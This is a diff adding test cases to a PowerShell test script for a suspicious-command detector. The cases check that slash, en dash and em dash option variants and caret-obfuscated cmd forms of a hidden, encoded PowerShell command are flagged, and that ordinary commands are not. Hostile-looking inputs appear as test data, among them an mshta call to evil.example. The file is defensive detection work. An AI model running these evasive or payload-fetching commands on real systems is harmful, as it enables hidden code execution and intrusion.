@@ -9,6 +9,12 @@ function Assert-That([bool]$Condition,[string]$Message){if(-not $Condition){thro
 
 # 1. Text checks (no system access).
 Assert-That ((Test-YumThreatCommand 'powershell.exe -NoProfile -w hidden -enc SQBFAFgA') -ne '') 'An encoded PowerShell command is flagged.'
+# 5.28.8 (GitHub #58): "/" or an en/em dash as the option dash, and carets cmd drops, are the same command.
+foreach($c in @('powershell.exe /w hidden /enc SQBFAFgA',('powershell.exe {0}w hidden {0}enc SQBFAFgA' -f [char]0x2013),('powershell.exe {0}enc SQBFAFgA' -f [char]0x2014),'cmd /c p^owershell -w h^idden -e^nc SQBFAFgA')){
+    Assert-That ((Test-YumThreatCommand $c) -ne '') ('#58 form is flagged: {0}' -f $c)
+}
+Assert-That ((Test-YumThreatCommand 'powershell.exe -File "C:\Program Files\Tool\a.ps1" -Environment prod') -eq '') 'A -Environment parameter is not an encoded command.'
+Assert-That ((Test-YumThreatCommand 'cmd /c xcopy /e /i "C:\Data" "D:\Backup"') -eq '') 'xcopy /e is not PowerShell.'
 Assert-That ((Test-YumThreatCommand ('"{0}\AppData\Local\Temp\upd.exe" /q' -f $env:USERPROFILE)) -ne '') 'A program started from Temp is flagged.'
 Assert-That ((Test-YumThreatCommand 'mshta.exe http://evil.example/x.hta') -ne '') 'mshta with a web address is flagged.'
 Assert-That ((Test-YumThreatCommand '"C:\Program Files\Steam\steam.exe" -silent') -eq '') 'A normal program in Program Files is not flagged.'
